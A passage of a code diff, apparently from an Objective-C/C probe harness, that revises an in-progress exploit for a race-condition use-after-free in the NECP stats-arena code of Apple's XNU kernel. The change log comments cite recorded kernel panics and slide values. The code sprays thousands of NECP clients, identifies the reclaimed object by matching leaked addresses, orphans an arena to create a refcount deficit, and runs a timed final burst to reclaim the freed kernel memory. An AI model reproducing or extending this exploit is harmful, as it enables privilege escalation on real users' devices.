@@ -280,6 +280,16 @@ void ProbeVNLink(void) {
 // (panic-full-2026-12-16-201742, slide 0x3c89c000, stack necp_arena_info_free
 // <- destroy_client_flow_registration <- destroy_client <- necp_client_remove).
 //
+// probe28 run 1 (50ba816): B0..B3 IDENT survivors=0 (D=0, no race hit; thread_call
+// re-arm updates the pending deadline, so earlier arms are superseded); B4 hit
+// D>=2 and panicked chain VERIFY 11764 at cleanup REMOVE (panic 21:15:19.784,
+// slide 0x3e254000). Fix in probe29: X identification primarily by page-matching
+// V1's uaddr against the spray su uaddrs (no syscalls); REMOVE/safe_read survivor
+// check only as fallback when pagematch==0. Non-X spray fds are cleanly closed
+// and fresh fds opened for the final burst (close() does not arm the callout).
+// Pool raised to 2048 clients (A3 calib: arena-create ~40us, empty-client close
+// ~0.5us -> stale window ~1ms vs arena-create 40us).
+//
 // probe28 (no defunct): after D=1 burst/V1, close owner fdX FIRST -> orphan naiX
 // (chain null, stored=1 = f1 only, arena alive, fdA.active still alias). Add f2
 // (pool MAX-id client) + f3 (other) -> count 3; bogus REMOVE arms 10s callout;
@@ -315,7 +325,7 @@ void ProbeVNLink(void) {
 #define P26_BALL_FLOWS 4
 #define P26_SPRAY_THREADS 8
 #define P26_SPRAY_CAP 512
-#define P28_POOL 1024
+#define P28_POOL 2048
 
 struct p26_warg {
     int kind;
@@ -673,7 +683,7 @@ static void p26_reset_counters(void) {
 }
 
 void ProbeVNLinkRace(void) {
-    [[ProbeLog shared] log:@"probe28: start NECP stats-arena race: D=1 -> orphan arena (close owner first) -> callout active-branch deficit -> ordered-close stale release window + final arena burst"];
+    [[ProbeLog shared] log:@"probe29: start NECP stats-arena race: D=1 -> orphan arena (close owner first) -> callout active-branch deficit -> ordered-close stale release window + final arena burst"];
 
     // ================= RLIMIT_NOFILE =================
     int fd_budget = 192;
@@ -687,7 +697,7 @@ void ProbeVNLinkRace(void) {
         int sr = setrlimit(RLIMIT_NOFILE, &nr);
         int sre = errno;
         int gr1 = getrlimit(RLIMIT_NOFILE, &rl1);
-        [[ProbeLog shared] log:@"probe28: rlimit NOFILE get0=%d cur=%llu max=%llu set=%d e=%d get1=%d cur=%llu max=%llu",
+        [[ProbeLog shared] log:@"probe29: rlimit NOFILE get0=%d cur=%llu max=%llu set=%d e=%d get1=%d cur=%llu max=%llu",
             gr0, (unsigned long long)rl0.rlim_cur, (unsigned long long)rl0.rlim_max,
             sr, sre, gr1, (unsigned long long)rl1.rlim_cur, (unsigned long long)rl1.rlim_max];
         if (gr1 == 0 && rl1.rlim_cur > 128) {
@@ -696,7 +706,7 @@ void ProbeVNLinkRace(void) {
             if (lim > P26_SPRAY_CAP) lim = P26_SPRAY_CAP;
             fd_budget = (int)lim;
         }
-        [[ProbeLog shared] log:@"probe28: spray threads=%d cap=%d fd_budget=%d", P26_SPRAY_THREADS, P26_SPRAY_CAP, fd_budget];
+        [[ProbeLog shared] log:@"probe29: spray threads=%d cap=%d fd_budget=%d", P26_SPRAY_THREADS, P26_SPRAY_CAP, fd_budget];
     }
 
     // ================= Phase A: capability + mincore vec oracle baseline =================
@@ -704,7 +714,7 @@ void ProbeVNLinkRace(void) {
         errno = 0;
         long fd = syscall(SYS_NECP_OPEN, 0);
         int e = errno;
-        [[ProbeLog shared] log:@"probe28: A necp_open(0) -> fd=%ld errno=%d", fd, e];
+        [[ProbeLog shared] log:@"probe29: A necp_open(0) -> fd=%ld errno=%d", fd, e];
         if (fd >= 0) {
             uint8_t c1[16], c2[16];
             uint64_t su1 = 0;
@@ -714,7 +724,7 @@ void ProbeVNLinkRace(void) {
             int e1 = errno;
             long r2 = p26_add_client((int)fd, c2);
             int e2 = errno;
-            [[ProbeLog shared] log:@"probe28: A ADD c1 r=%ld e=%d nz=%d ; ADD c2 r=%ld e=%d nz=%d distinct=%d",
+            [[ProbeLog shared] log:@"probe29: A ADD c1 r=%ld e=%d nz=%d ; ADD c2 r=%ld e=%d nz=%d distinct=%d",
                 r1, e1, p26_uuid_nonzero(c1), r2, e2, p26_uuid_nonzero(c2), !p26_uuid_equal(c1, c2)];
             if (r1 == 0 && r2 == 0) {
                 uint8_t b1[60], b2[60];
@@ -725,7 +735,7 @@ void ProbeVNLinkRace(void) {
                 long f2 = p26_add_flow((int)fd, c2, b2);
                 int fe2 = errno;
                 memcpy(&su2, b2 + 52, 8);
-                [[ProbeLog shared] log:@"probe28: A ADD_FLOW c1 r=%ld e=%d reg=%d stats=%d ; c2 r=%ld e=%d reg=%d stats=%d",
+                [[ProbeLog shared] log:@"probe29: A ADD_FLOW c1 r=%ld e=%d reg=%d stats=%d ; c2 r=%ld e=%d reg=%d stats=%d",
                     f1, fe1, p26_uuid_nonzero(b1 + 16), su1 != 0,
                     f2, fe2, p26_uuid_nonzero(b2 + 16), su2 != 0];
                 if (su1) {
@@ -736,27 +746,27 @@ void ProbeVNLinkRace(void) {
                     volatile uint8_t t2 = *(volatile uint8_t *)(uintptr_t)su2;
                     (void)t2;
                 }
-                [[ProbeLog shared] log:@"probe28: A pre vec su1=%d su2=%d mapped=%d/%d",
+                [[ProbeLog shared] log:@"probe29: A pre vec su1=%d su2=%d mapped=%d/%d",
                     p26_mapping_vec(su1), p26_mapping_vec(su2),
                     p26_mapping_present(su1), p26_mapping_present(su2)];
                 if (f1 == 0 && p26_uuid_nonzero(b1 + 16)) {
                     long rr = p26_remove_flow((int)fd, b1 + 16);
                     int re = errno;
-                    [[ProbeLog shared] log:@"probe28: A REMOVE_FLOW c1 r=%ld e=%d", rr, re];
+                    [[ProbeLog shared] log:@"probe29: A REMOVE_FLOW c1 r=%ld e=%d", rr, re];
                 }
                 if (f2 == 0 && p26_uuid_nonzero(b2 + 16)) {
                     long rr = p26_remove_flow((int)fd, b2 + 16);
                     int re = errno;
-                    [[ProbeLog shared] log:@"probe28: A REMOVE_FLOW c2 r=%ld e=%d", rr, re];
+                    [[ProbeLog shared] log:@"probe29: A REMOVE_FLOW c2 r=%ld e=%d", rr, re];
                 }
                 long rc1 = p26_remove_client((int)fd, c1);
                 int ec1 = errno;
                 long rc2 = p26_remove_client((int)fd, c2);
                 int ec2 = errno;
-                [[ProbeLog shared] log:@"probe28: A REMOVE c1 r=%ld e=%d ; REMOVE c2 r=%ld e=%d", rc1, ec1, rc2, ec2];
+                [[ProbeLog shared] log:@"probe29: A REMOVE c1 r=%ld e=%d ; REMOVE c2 r=%ld e=%d", rc1, ec1, rc2, ec2];
             }
             close((int)fd);
-            [[ProbeLog shared] log:@"probe28: A post close vec su1=%d mapped=%d", p26_mapping_vec(su1), p26_mapping_present(su1)];
+            [[ProbeLog shared] log:@"probe29: A post close vec su1=%d mapped=%d", p26_mapping_vec(su1), p26_mapping_present(su1)];
         }
     }
 
@@ -788,7 +798,7 @@ void ProbeVNLinkRace(void) {
             if (cfds[i] >= 0) close(cfds[i]);
         }
         double dt_cclose = vnl_now() - t1;
-        [[ProbeLog shared] log:@"probe28: A3 arena-create calib n=%d ok=%d create_ms=%.2f per_us=%.1f close_ms=%.2f",
+        [[ProbeLog shared] log:@"probe29: A3 arena-create calib n=%d ok=%d create_ms=%.2f per_us=%.1f close_ms=%.2f",
             cready, cok, dt_create * 1000.0, cready ? dt_create * 1e6 / cready : -1.0, dt_cclose * 1000.0];
 
         enum { CAL_CLIENTS = 256 };
@@ -805,7 +815,7 @@ void ProbeVNLinkRace(void) {
             double t3 = vnl_now();
             close(cfd);
             double t4 = vnl_now();
-            [[ProbeLog shared] log:@"probe28: A3 empty-client calib added=%d add_ms=%.2f close_ms=%.2f per_client_us=%.2f",
+            [[ProbeLog shared] log:@"probe29: A3 empty-client calib added=%d add_ms=%.2f close_ms=%.2f per_client_us=%.2f",
                 cadded, (t3 - t2) * 1000.0, (t4 - t3) * 1000.0,
                 cadded ? (t4 - t3) * 1e6 / cadded : -1.0];
         }
@@ -833,7 +843,7 @@ void ProbeVNLinkRace(void) {
             errno = 0;
             int fd = (int)syscall(SYS_NECP_OPEN, 0);
             if (fd < 0) {
-                [[ProbeLog shared] log:@"probe28: B%d necp_open failed errno=%d", attempt, errno];
+                [[ProbeLog shared] log:@"probe29: B%d necp_open failed errno=%d", attempt, errno];
                 return;
             }
             double ta = vnl_now();
@@ -864,13 +874,13 @@ void ProbeVNLinkRace(void) {
                 (void)ov;
                 avec0 = p26_mapping_vec(oracle);
             }
-            [[ProbeLog shared] log:@"probe28: B%d anchor add_client r=%ld e=%d add_flow r=%ld e=%d reg=%d su=%llu vec=%d t=%.3f",
+            [[ProbeLog shared] log:@"probe29: B%d anchor add_client r=%ld e=%d add_flow r=%ld e=%d reg=%d su=%llu vec=%d t=%.3f",
                 attempt, ar, are, af, afe, p26_uuid_nonzero(areg), oracle, avec0, vnl_now() - ta];
 
             // 2) arm delayed necp_close_empty_arenas_tcall: bogus REMOVE idle check sees use_count==3
             long armr0 = p26_remove_bogus(fd);
             int arme0 = errno;
-            [[ProbeLog shared] log:@"probe28: B%d armed idle-check bogus REMOVE r=%ld e=%d t=%.3f (callout due ~+10-11s)",
+            [[ProbeLog shared] log:@"probe29: B%d armed idle-check bogus REMOVE r=%ld e=%d t=%.3f (callout due ~+10-11s)",
                 attempt, armr0, arme0, vnl_now() - ta];
 
             // 2b) 32 ballast clients x 4 stats flows = 128 persistent arena refs
@@ -890,7 +900,7 @@ void ProbeVNLinkRace(void) {
                     if (p26_add_flow(fd, bcid, bbuf) == 0) ball_flows_ok++;
                 }
             }
-            [[ProbeLog shared] log:@"probe28: B%d ballast clients=%d flows=%d t=%.3f",
+            [[ProbeLog shared] log:@"probe29: B%d ballast clients=%d flows=%d t=%.3f",
                 attempt, ball_clients_ok, ball_flows_ok, vnl_now() - ta];
 
             // 3) 6 adder clients each 1 stats flow -> L=7 flows, stored=9 at D=0
@@ -914,7 +924,7 @@ void ProbeVNLinkRace(void) {
                     }
                 }
             }
-            [[ProbeLog shared] log:@"probe28: B%d adders_ready=%d anchor_ok=%d ballast_flows=%d dur=%.1fs L0=%d stored0=%d t=%.3f",
+            [[ProbeLog shared] log:@"probe29: B%d adders_ready=%d anchor_ok=%d ballast_flows=%d dur=%.1fs L0=%d stored0=%d t=%.3f",
                 attempt, pre_ok, (af == 0) ? 1 : 0, ball_flows_ok, dur,
                 ball_flows_ok + pre_ok + ((af == 0) ? 1 : 0),
                 ball_flows_ok + pre_ok + ((af == 0) ? 1 : 0) + 2, vnl_now() - ta];
@@ -926,7 +936,7 @@ void ProbeVNLinkRace(void) {
             }
             pthread_t bth;
             int bstarted = (pthread_create(&bth, NULL, p26_burst_worker, (void *)(intptr_t)fd) == 0);
-            [[ProbeLog shared] log:@"probe28: B%d started adders=%d burst=%d t=%.3f", attempt, astarted, bstarted, vnl_now() - ta];
+            [[ProbeLog shared] log:@"probe29: B%d started adders=%d burst=%d t=%.3f", attempt, astarted, bstarted, vnl_now() - ta];
 
             double t0 = vnl_now();
             double tlast = t0;
@@ -935,7 +945,7 @@ void ProbeVNLinkRace(void) {
                 double tl = vnl_now();
                 if (tl - tlast >= 1.0 && (tl - t0) < (dur - 0.2)) {
                     tlast = tl;
-                    [[ProbeLog shared] log:@"probe28: B%d t=%.1f/%.1fs burst{cyc=%ld,add=%ld,rm=%ld,aerr=%ld,rerr=%ld} add{cyc=%ld,af=%ld,rf=%ld,err=%ld}",
+                    [[ProbeLog shared] log:@"probe29: B%d t=%.1f/%.1fs burst{cyc=%ld,add=%ld,rm=%ld,aerr=%ld,rerr=%ld} add{cyc=%ld,af=%ld,rf=%ld,err=%ld}",
                         attempt, tl - t0, dur,
                         (long)atomic_load(&g_p26_burst_cycles), (long)atomic_load(&g_p26_burst_add_ok),
                         (long)atomic_load(&g_p26_burst_rm_ok), (long)atomic_load(&g_p26_burst_add_err),
@@ -944,7 +954,7 @@ void ProbeVNLinkRace(void) {
                         (long)atomic_load(&g_p26_rm_flow_ok), (long)atomic_load(&g_p26_add_flow_err)];
                 }
             }
-            [[ProbeLog shared] log:@"probe28: B%d churn done, stopping burst{cyc=%ld,add=%ld,rm=%ld,aerr=%ld,rerr=%ld} add{cyc=%ld,af=%ld,rf=%ld,err=%ld} t=%.3f",
+            [[ProbeLog shared] log:@"probe29: B%d churn done, stopping burst{cyc=%ld,add=%ld,rm=%ld,aerr=%ld,rerr=%ld} add{cyc=%ld,af=%ld,rf=%ld,err=%ld} t=%.3f",
                 attempt,
                 (long)atomic_load(&g_p26_burst_cycles), (long)atomic_load(&g_p26_burst_add_ok),
                 (long)atomic_load(&g_p26_burst_rm_ok), (long)atomic_load(&g_p26_burst_add_err),
@@ -956,9 +966,9 @@ void ProbeVNLinkRace(void) {
             for (int i = 0; i < P26_ADDER_WORKERS; i++) {
                 if (i < astarted) pthread_join(ath[i], NULL);
             }
-            [[ProbeLog shared] log:@"probe28: B%d adders joined t=%.3f", attempt, vnl_now() - ta];
+            [[ProbeLog shared] log:@"probe29: B%d adders joined t=%.3f", attempt, vnl_now() - ta];
             if (bstarted) pthread_join(bth, NULL);
-            [[ProbeLog shared] log:@"probe28: B%d burst worker joined t=%.3f", attempt, vnl_now() - ta];
+            [[ProbeLog shared] log:@"probe29: B%d burst worker joined t=%.3f", attempt, vnl_now() - ta];
 
             // 4) remove ballast clients, adder clients, and anchor client -> L=0
             int removed = 0;
@@ -973,18 +983,18 @@ void ProbeVNLinkRace(void) {
                     ball_removed++;
                 } else {
                     ball_err++;
-                    [[ProbeLog shared] log:@"probe28: B%d remove_ballast %d r=%ld e=%d t=%.3f",
+                    [[ProbeLog shared] log:@"probe29: B%d remove_ballast %d r=%ld e=%d t=%.3f",
                         attempt, c, rr, re, vnl_now() - ta];
                 }
             }
-            [[ProbeLog shared] log:@"probe28: B%d ballast removed=%d err=%d removed_total=%d t=%.3f",
+            [[ProbeLog shared] log:@"probe29: B%d ballast removed=%d err=%d removed_total=%d t=%.3f",
                 attempt, ball_removed, ball_err, removed, vnl_now() - ta];
             for (int i = 0; i < P26_ADDER_WORKERS; i++) {
                 if (!p26_uuid_nonzero(wargs[i].cid)) continue;
                 long rr = p26_remove_client(fd, wargs[i].cid);
                 int re = errno;
                 if (rr == 0) removed++;
-                [[ProbeLog shared] log:@"probe28: B%d remove_adder %d r=%ld e=%d removed=%d t=%.3f",
+                [[ProbeLog shared] log:@"probe29: B%d remove_adder %d r=%ld e=%d removed=%d t=%.3f",
                     attempt, i, rr, re, removed, vnl_now() - ta];
             }
             long racc = -1;
@@ -997,7 +1007,7 @@ void ProbeVNLinkRace(void) {
             double tw = vnl_now();
             int ovec_pre = oracle ? p26_mapping_vec(oracle) : -2;
             int oracle_ok = (oracle && ovec_pre >= 0 && (ovec_pre & 1)) ? 1 : 0;
-            [[ProbeLog shared] log:@"probe28: B%d removed anchor client r=%ld e=%d total_removed=%d L=0 oracle=%llu ovec_pre=%d oracle_ok=%d t=%.3f",
+            [[ProbeLog shared] log:@"probe29: B%d removed anchor client r=%ld e=%d total_removed=%d L=0 oracle=%llu ovec_pre=%d oracle_ok=%d t=%.3f",
                 attempt, racc, racce, removed, oracle, ovec_pre, oracle_ok, tw - ta];
 
             // 5) create spray pool threads (stage fds+clients, then wait for gate)
@@ -1021,7 +1031,7 @@ void ProbeVNLinkRace(void) {
                 sargs[i].interval_us = paced_interval_us;
                 if (pthread_create(&sth[i], NULL, p26_spray_thread, &sargs[i]) == 0) sstarted++;
             }
-            [[ProbeLog shared] log:@"probe28: B%d burst pool threads=%d per=%d mode=%s interval_us=%d t=%.3f",
+            [[ProbeLog shared] log:@"probe29: B%d burst pool threads=%d per=%d mode=%s interval_us=%d t=%.3f",
                 attempt, sstarted, per, oracle_ok ? "oracle" : "timed", paced_interval_us, vnl_now() - ta];
 
             // 6) wait for the idle callout to free the arena (oracle) or sleep to timed window
@@ -1072,7 +1082,7 @@ void ProbeVNLinkRace(void) {
             int burst_flow_ok = atomic_load(&g_p26_flow_ok);
             int burst_flow_fail = atomic_load(&g_p26_flow_fail);
             int ovec_after = oracle ? p26_mapping_vec(oracle) : -2;
-            [[ProbeLog shared] log:@"probe28: B%d burst done trig=%d t_trig=%.3f t_done=%.3f staged=%d flow_ok=%d flow_fail=%d ovec_after=%d t=%.3f",
+            [[ProbeLog shared] log:@"probe29: B%d burst done trig=%d t_trig=%.3f t_done=%.3f staged=%d flow_ok=%d flow_fail=%d ovec_after=%d t=%.3f",
                 attempt, trig_mode, t_trig, t_burst_done, staged, burst_flow_ok, burst_flow_fail, ovec_after, vnl_now() - ta];
 
             // 7) probe28: create empty-client pool on fdA; close-order control needs f1 on MIN-id client, f2 on MAX-id client
@@ -1098,10 +1108,10 @@ void ProbeVNLinkRace(void) {
                     break;
                 }
             }
-            [[ProbeLog shared] log:@"probe28: B%d POOL ok=%d imin=%d imax=%d iother=%d dt=%.3f t=%.3f",
+            [[ProbeLog shared] log:@"probe29: B%d POOL ok=%d imin=%d imax=%d iother=%d dt=%.3f t=%.3f",
                 attempt, pool_ok, imin, imax, iother, vnl_now() - t_pool0, vnl_now() - ta];
             if (pool_ok < 8 || imin < 0 || imax < 0 || iother < 0) {
-                [[ProbeLog shared] log:@"probe28: B%d pool failed -> stop probe (fds left open)", attempt];
+                [[ProbeLog shared] log:@"probe29: B%d pool failed -> stop probe (fds left open)", attempt];
                 return;
             }
 
@@ -1117,46 +1127,89 @@ void ProbeVNLinkRace(void) {
                 memcpy(f1reg, nbuf + 16, 16);
                 memcpy(&nu, nbuf + 52, 8);
             }
-            [[ProbeLog shared] log:@"probe28: B%d V1 add_flow(min) r=%ld e=%d reg=%d uaddr=%llu safe=%d vec=%d t=%.3f",
+            [[ProbeLog shared] log:@"probe29: B%d V1 add_flow(min) r=%ld e=%d reg=%d uaddr=%llu safe=%d vec=%d t=%.3f",
                 attempt, nf, nfe, p26_uuid_nonzero(f1reg), nu, p26_safe_read(nu), p26_mapping_vec(nu), vnl_now() - ta];
             if (nf != 0 || !p26_uuid_nonzero(f1reg)) {
-                [[ProbeLog shared] log:@"probe28: B%d V1 failed -> stop probe (fds left open)", attempt];
+                [[ProbeLog shared] log:@"probe29: B%d V1 failed -> stop probe (fds left open)", attempt];
                 return;
             }
 
-            // 8) identify X: REMOVE client from every staged spray fd; only X's su uaddr stays mapped (f1 kstats keeps X's slab/segment)
+            // 8) identify X WITHOUT any syscall (avoid callout re-arm): V1's uaddr (nu) came from X's kstats cache right
+            //    after flowX's su, so both live in the same 4KB page (same IOSKMapper mapping / same slab segment).
+            //    For D=0, V1 created a brand-new arena whose mapping pages are disjoint from every spray su.
             double t_ident0 = vnl_now();
-            int rm_ok = 0, rm_fail = 0;
-            for (int i = 0; i < P26_SPRAY_CAP; i++) {
-                if (!g_p26_spray_ready[i]) continue;
-                int sfd = g_p26_spray_fds[i];
-                if (sfd < 0) continue;
-                long rr = p26_remove_client(sfd, g_p26_spray_cids[i]);
-                if (rr == 0) {
-                    g_p26_rm_ok_idx[i] = 1;
-                    rm_ok++;
-                } else {
-                    rm_fail++;
-                }
-            }
             int survivors = 0, sx = -1, sx_vec = -9;
+            uint64_t sx_su = 0;
+            int64_t best_diff = 0;
+            int any_idx = -1;
+            uint64_t any_diff = ~0ULL;
             for (int i = 0; i < P26_SPRAY_CAP; i++) {
-                if (!g_p26_rm_ok_idx[i]) continue;
                 uint64_t su = g_p26_spray_uaddrs[i];
-                if (!su) continue;
-                if (p26_safe_read(su) == 1) {
+                if (!su || su == nu) continue;
+                {
+                    uint64_t ad = (nu >= su) ? (nu - su) : (su - nu);
+                    if (ad < any_diff) {
+                        any_diff = ad;
+                        any_idx = i;
+                    }
+                }
+                if ((su & ~0xFFFULL) == (nu & ~0xFFFULL)) {
+                    int64_t d = (int64_t)nu - (int64_t)su;
+                    if (d < 0) d = -d;
                     survivors++;
-                    if (sx < 0) {
+                    if (sx < 0 || d < best_diff) {
                         sx = i;
+                        best_diff = d;
+                        sx_su = su;
                         sx_vec = p26_mapping_vec(su);
                     }
                 }
             }
-            [[ProbeLog shared] log:@"probe28: B%d IDENT rm_ok=%d rm_fail=%d survivors=%d first_idx=%d first_vec=%d dt=%.3f t=%.3f",
-                attempt, rm_ok, rm_fail, survivors, sx, sx_vec, vnl_now() - t_ident0, vnl_now() - ta];
+            [[ProbeLog shared] log:@"probe29: B%d IDENT pagematch=%d idx=%d diff=%lld su=%llu nu=%llu vec=%d any_idx=%d any_diff=%llu dt=%.3f t=%.3f",
+                attempt, survivors, sx, (long long)best_diff, sx_su, nu, sx_vec, any_idx, (unsigned long long)any_diff, vnl_now() - t_ident0, vnl_now() - ta];
 
             if (survivors == 0) {
-                [[ProbeLog shared] log:@"probe28: B%d IDENT none -> D<=0 fallback: close fdA + spray fds", attempt];
+                // fallback identification (handles a page-crossing object stride): REMOVE clients on all spray fds;
+                // only X's su stays readable (f1 kstats keeps X's slab/segment mapped). Any callout armed here is
+                // superseded by the fresh arm in step 11 (or by the next attempt's arm on the D=0 fallback path).
+                int rm_ok2 = 0, rm_fail2 = 0;
+                double t_id2 = vnl_now();
+                for (int i = 0; i < P26_SPRAY_CAP; i++) {
+                    if (!g_p26_spray_ready[i]) continue;
+                    int sfd = g_p26_spray_fds[i];
+                    if (sfd < 0) continue;
+                    long rr = p26_remove_client(sfd, g_p26_spray_cids[i]);
+                    if (rr == 0) {
+                        g_p26_rm_ok_idx[i] = 1;
+                        rm_ok2++;
+                    } else {
+                        rm_fail2++;
+                    }
+                }
+                int surv2 = 0, sx2 = -1, sx2_vec = -9;
+                for (int i = 0; i < P26_SPRAY_CAP; i++) {
+                    if (!g_p26_rm_ok_idx[i]) continue;
+                    uint64_t su = g_p26_spray_uaddrs[i];
+                    if (!su) continue;
+                    if (p26_safe_read(su) == 1) {
+                        surv2++;
+                        if (sx2 < 0) {
+                            sx2 = i;
+                            sx2_vec = p26_mapping_vec(su);
+                        }
+                    }
+                }
+                [[ProbeLog shared] log:@"probe29: B%d IDENT2 rem rm_ok=%d rm_fail=%d survivors=%d idx=%d vec=%d dt=%.3f t=%.3f",
+                    attempt, rm_ok2, rm_fail2, surv2, sx2, sx2_vec, vnl_now() - t_id2, vnl_now() - ta];
+                if (surv2 > 0) {
+                    survivors = surv2;
+                    sx = sx2;
+                    sx_vec = sx2_vec;
+                }
+            }
+
+            if (survivors == 0) {
+                [[ProbeLog shared] log:@"probe29: B%d IDENT none -> D<=0 fallback: close fdA + spray fds", attempt];
                 close(fd);
                 int sclosed = 0;
                 for (int i = 0; i < P26_SPRAY_CAP; i++) {
@@ -1166,12 +1219,12 @@ void ProbeVNLinkRace(void) {
                         sclosed++;
                     }
                 }
-                [[ProbeLog shared] log:@"probe28: B%d fallback closed fdA + spray fds=%d cleanly; next attempt t=%.3f", attempt, sclosed, vnl_now() - ta];
+                [[ProbeLog shared] log:@"probe29: B%d fallback closed fdA + spray fds=%d cleanly; next attempt t=%.3f", attempt, sclosed, vnl_now() - ta];
                 usleep(150000);
                 continue;
             }
             if (survivors != 1) {
-                [[ProbeLog shared] log:@"probe28: B%d IDENT ambiguous survivors=%d -> stop probe (fds left open)", attempt, survivors];
+                [[ProbeLog shared] log:@"probe29: B%d IDENT ambiguous pagematch=%d -> stop probe (fds left open)", attempt, survivors];
                 return;
             }
 
@@ -1180,7 +1233,7 @@ void ProbeVNLinkRace(void) {
             double t_orph0 = vnl_now();
             close(sfdX);
             g_p26_spray_fds[sx] = -1;
-            [[ProbeLog shared] log:@"probe28: B%d ORPHAN closed fdX=%d (idx=%d) dt=%.3f t=%.3f (naiX stored=1 chain=null fdA.active alias)",
+            [[ProbeLog shared] log:@"probe29: B%d ORPHAN closed fdX=%d (idx=%d) dt=%.3f t=%.3f (naiX stored=1 chain=null fdA.active alias)",
                 attempt, sfdX, sx, vnl_now() - t_orph0, vnl_now() - ta];
 
             // 10) add f2 (pool MAX) and f3 (pool other) on fdA -> alias retain naiX 1->2->3
@@ -1195,10 +1248,10 @@ void ProbeVNLinkRace(void) {
             long af3 = p26_add_flow(fd, p28_pool[iother], b3);
             int af3e = errno;
             if (af3 == 0) memcpy(f3reg, b3 + 16, 16);
-            [[ProbeLog shared] log:@"probe28: B%d add f2(max) r=%ld e=%d reg=%d ; f3(other) r=%ld e=%d reg=%d t=%.3f",
+            [[ProbeLog shared] log:@"probe29: B%d add f2(max) r=%ld e=%d reg=%d ; f3(other) r=%ld e=%d reg=%d t=%.3f",
                 attempt, af2, af2e, p26_uuid_nonzero(f2reg), af3, af3e, p26_uuid_nonzero(f3reg), vnl_now() - ta];
             if (af2 != 0 || af3 != 0 || !p26_uuid_nonzero(f2reg) || !p26_uuid_nonzero(f3reg)) {
-                [[ProbeLog shared] log:@"probe28: B%d add f2/f3 failed -> stop probe (fds left open)", attempt];
+                [[ProbeLog shared] log:@"probe29: B%d add f2/f3 failed -> stop probe (fds left open)", attempt];
                 return;
             }
 
@@ -1206,39 +1259,55 @@ void ProbeVNLinkRace(void) {
             long armr = p26_remove_bogus(fd);
             int arme = errno;
             double t_arm = vnl_now();
-            [[ProbeLog shared] log:@"probe28: B%d ARM bogus REMOVE r=%ld e=%d (active use_count==3) t=%.3f",
+            [[ProbeLog shared] log:@"probe29: B%d ARM bogus REMOVE r=%ld e=%d (active use_count==3) t=%.3f",
                 attempt, armr, arme, t_arm - ta];
             long rf3 = p26_remove_flow(fd, f3reg);
             int rf3e = errno;
-            [[ProbeLog shared] log:@"probe28: B%d remove f3 r=%ld e=%d (count 3->2; f1@min f2@max live) t=%.3f",
+            [[ProbeLog shared] log:@"probe29: B%d remove f3 r=%ld e=%d (count 3->2; f1@min f2@max live) t=%.3f",
                 attempt, rf3, rf3e, vnl_now() - ta];
 
             double wait_until = t_arm + 12.0;
             double noww = vnl_now();
             if (noww < wait_until) usleep((useconds_t)((wait_until - noww) * 1000000.0));
-            [[ProbeLog shared] log:@"probe28: B%d CALLOUT wait done t_arm+%.3f (expect fdA.active NULL, naiX stored=1 vs 2 flows: deficit 1, chain null) t=%.3f",
+            [[ProbeLog shared] log:@"probe29: B%d CALLOUT wait done t_arm+%.3f (expect fdA.active NULL, naiX stored=1 vs 2 flows: deficit 1, chain null) t=%.3f",
                 attempt, vnl_now() - t_arm, vnl_now() - ta];
 
-            // 12) restage clients on burst fds (callout freed their arenas -> active NULL) for final arena burst
-            int restaged = 0;
+            // 12) close the 511 untouched spray fds (still count 3 active+list+flow -> clean normal close; close() does not
+            //     arm the callout), then open fresh fds + clients (active==NULL) for the final arena burst.
+            int sclosed = 0;
+            double t_rc0 = vnl_now();
             for (int i = 0; i < P26_SPRAY_CAP; i++) {
                 g_p28_burst_fds[i] = -1;
                 g_p28_burst_ready[i] = 0;
                 if (i == sx) continue;
                 int sfd = g_p26_spray_fds[i];
-                if (sfd < 0) continue;
-                uint8_t cid2[16];
-                long r = p26_add_client(sfd, cid2);
-                if (r == 0 && p26_uuid_nonzero(cid2)) {
-                    memcpy(g_p28_burst_cids[i], cid2, 16);
-                    g_p28_burst_fds[i] = sfd;
-                    g_p28_burst_ready[i] = 1;
-                    restaged++;
+                if (sfd >= 0) {
+                    close(sfd);
+                    g_p26_spray_fds[i] = -1;
+                    sclosed++;
                 }
             }
-            [[ProbeLog shared] log:@"probe28: B%d RESTAGE burst fds ready=%d t=%.3f", attempt, restaged, vnl_now() - ta];
+            int restaged = 0;
+            for (int i = 0; i < P26_SPRAY_CAP; i++) {
+                if (i == sx) continue;
+                errno = 0;
+                long s = syscall(SYS_NECP_OPEN, 0);
+                if (s < 0) break;
+                int nfd = (int)s;
+                uint8_t cid2[16];
+                long r = p26_add_client(nfd, cid2);
+                if (r == 0 && p26_uuid_nonzero(cid2)) {
+                    memcpy(g_p28_burst_cids[i], cid2, 16);
+                    g_p28_burst_fds[i] = nfd;
+                    g_p28_burst_ready[i] = 1;
+                    restaged++;
+                } else {
+                    close(nfd);
+                }
+            }
+            [[ProbeLog shared] log:@"probe29: B%d RESTAGE closed_old=%d opened_ready=%d dt=%.3f t=%.3f", attempt, sclosed, restaged, vnl_now() - t_rc0, vnl_now() - ta];
             if (restaged < 16) {
-                [[ProbeLog shared] log:@"probe28: B%d restage too few -> stop probe (fds left open)", attempt];
+                [[ProbeLog shared] log:@"probe29: B%d restage too few -> stop probe (fds left open)", attempt];
                 return;
             }
 
@@ -1255,23 +1324,23 @@ void ProbeVNLinkRace(void) {
             for (int i = 0; i < P26_SPRAY_THREADS; i++) {
                 if (pthread_create(&fth[i], NULL, p28_final_worker, NULL) == 0) fstarted++;
             }
-            [[ProbeLog shared] log:@"probe28: B%d FINAL burst threads=%d pool=%d ready=%d; open gate + close(fdA) t=%.3f",
+            [[ProbeLog shared] log:@"probe29: B%d FINAL burst threads=%d pool=%d ready=%d; open gate + close(fdA) t=%.3f",
                 attempt, fstarted, pool_ok, restaged, vnl_now() - ta];
             for (int spin = 0; spin < 5000 && atomic_load(&g_p28_ready_threads) < fstarted; spin++) usleep(100);
             double t_close0 = vnl_now();
             p26_gate_set(1);
             close(fd);
             double t_close1 = vnl_now();
-            [[ProbeLog shared] log:@"probe28: B%d CLOSE_FD RETURNED NO PANIC close_ms=%.2f ok=%ld fail=%ld next=%ld (stale release absorbed by live slot OR callout missed) t=%.3f",
+            [[ProbeLog shared] log:@"probe29: B%d CLOSE_FD RETURNED NO PANIC close_ms=%.2f ok=%ld fail=%ld next=%ld (stale release absorbed by live slot OR callout missed) t=%.3f",
                 attempt, (t_close1 - t_close0) * 1000.0,
                 (long)atomic_load(&g_p28_ok), (long)atomic_load(&g_p28_fail), (long)atomic_load(&g_p28_next), vnl_now() - ta];
             for (int i = 0; i < fstarted; i++) pthread_join(fth[i], NULL);
-            [[ProbeLog shared] log:@"probe28: B%d FINAL burst joined ok=%ld fail=%ld next=%ld close_ms=%.2f t=%.3f",
